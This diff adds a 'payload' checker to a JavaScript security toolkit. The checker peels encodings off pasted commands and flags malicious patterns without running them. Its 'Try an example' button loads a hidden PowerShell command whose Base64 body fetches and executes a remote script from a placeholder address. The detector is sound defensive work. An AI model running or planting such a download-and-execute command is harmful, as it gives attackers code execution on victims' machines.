@@ -293,5 +293,23 @@
     });
   };
 
+  T.payload = function (pre, body, out) {
+    var u = U();
+    body.innerHTML = u.area("pl", "Script, command, request or encoded text", "Paste a PowerShell or shell command, a web request, a macro, a script or an encoded blob", '<button class="btn pri" data-go type="button">Check payload</button><button class="btn" data-eg type="button">Try an example</button>', "Looks for known malicious patterns, and peels Base64, PowerShell -enc, URL, hex and charcode encodings first. It never runs anything and sends nothing anywhere. A clean result does not mean the content is safe.");
+    var ta = body.querySelector("#pl"), SEV = { high: "critical", medium: "high", low: "medium" };
+    function run() {
+      var r = KPayload.analyze(ta.value);
+      var tone = /Very likely|Likely/.test(r.verdict) ? "critical" : r.verdict === "Suspicious" ? "high" : r.verdict === "Minor signs" ? "medium" : "low";
+      var head = '<div class="det"><div class="big"><span class="sev ' + tone + '">' + esc(r.verdict) + '</span></div><div><b>' + r.findings.length + " sign" + (r.findings.length === 1 ? "" : "s") + ' found</b><div class="muted">' + esc(r.note) + "</div></div></div>";
+      var list = r.findings.map(function (f) { return '<div class="rule"><span class="sev ' + SEV[f.sev] + '">' + esc(f.sev) + "</span><b>" + esc(f.title) + '</b><small><a href="#/hunts/' + esc(f.tech) + '">' + esc(f.tech) + "</a>" + (f.layer ? ", found after decoding layer " + f.layer : "") + '</small><div class="muted" style="flex-basis:100%">' + esc(f.why) + ' <code>' + esc(f.snippet) + "</code></div></div>"; }).join("");
+      var ind = r.indicators, il = ind.ips.map(function (x) { return '<a class="pill" href="#/lookup/' + encodeURIComponent(x) + '">' + esc(x) + "</a>"; }).concat(ind.domains.map(function (x) { return '<a class="pill" href="#/lookup/' + encodeURIComponent(x) + '">' + esc(x) + "</a>"; })).join(" ");
+      var lay = r.layers.length > 1 ? "<details><summary>Decoded layers (" + (r.layers.length - 1) + ")</summary>" + r.layers.slice(1).map(function (l) { return '<p class="muted">Layer ' + l.n + '</p><pre class="code"><code class="pl-l"></code></pre>'; }).join("") + "</details>" : "";
+      out.innerHTML = u.card("Result", head + (list || "") + (il ? '<h4 style="margin:14px 0 6px">Addresses inside it</h4><div class="tags">' + il + "</div>" : "") + lay);
+      [].forEach.call(out.querySelectorAll(".pl-l"), function (el, i) { el.textContent = r.layers[i + 1].t.slice(0, 4000); });
+    }
+    body.querySelector("[data-go]").onclick = run;
+    body.querySelector("[data-eg]").onclick = function () { ta.value = "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAuAHAAcwAxACcAKQA="; run(); };
+    if (pre) { ta.value = pre; run(); }
+  };
   G.Osint3 = { tools: T, parseExif: parseExif, profileLinks: profileLinks, findRules: findRules };
 })();
